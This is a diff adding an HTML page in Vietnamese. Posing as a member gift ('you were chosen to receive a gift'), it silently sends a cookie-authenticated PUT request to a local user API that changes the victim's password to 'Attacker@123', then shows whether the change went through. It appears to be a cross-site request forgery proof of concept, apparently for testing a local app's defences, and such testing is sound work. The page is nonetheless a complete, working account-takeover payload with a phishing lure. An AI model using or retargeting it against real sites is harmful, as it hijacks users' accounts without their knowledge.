@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<title>Quà tặng thành viên MỘC</title>
+<style>
+  body{font-family:system-ui,sans-serif;display:grid;place-items:center;min-height:100vh;background:#f2efe6;margin:0}
+  .card{background:#fff;padding:2rem 2.2rem;border-radius:14px;max-width:560px;width:100%;box-shadow:0 12px 32px rgba(0,0,0,.12)}
+  h2{margin:.2rem 0 .4rem;color:#2d5016}
+  .row{display:flex;justify-content:space-between;gap:1rem;font-size:.9rem;margin:.35rem 0}
+  .row b{color:#555}
+  pre{background:#1a2e1a;color:#cfe6c0;padding:.8rem;border-radius:8px;font-size:.78rem;overflow:auto;max-height:180px}
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>🎁 Chúc mừng! Bạn được chọn nhận quà</h2>
+  <p>Hệ thống đang tự động đồng bộ hồ sơ thành viên…</p>
+  <div class="row"><b>HTTP status</b><span id="st">—</span></div>
+  <div class="row"><b>Kết quả thật</b><span id="vd">đang chờ…</span></div>
+  <pre id="raw">…</pre>
+</div>
+<script>
+fetch('http://localhost:3000/api/users/me', {
+  method: 'PUT',
+  credentials: 'include',                 // gửi kèm cookie JWT của nạn nhân
+  headers: { 'Content-Type': 'application/json' },
+  body: JSON.stringify({ name: 'Thanh vien VIP', newPassword: 'Attacker@123' })
+})
+.then(async r => {
+  const t = await r.text();
+  document.getElementById('st').textContent = r.status + ' ' + r.statusText;
+  document.getElementById('raw').textContent = t || '(empty)';
+  document.getElementById('vd').textContent =
+    r.ok ? 'ĐỔI MẬT KHẨU THÀNH CÔNG' : 'BỊ CHẶN / LỖI';
+})
+.catch(e => {
+  document.getElementById('vd').textContent = 'NETWORK / PREFLIGHT LỖI';
+  document.getElementById('raw').textContent = String(e);
+});
+</script>
+</body>
+</html>
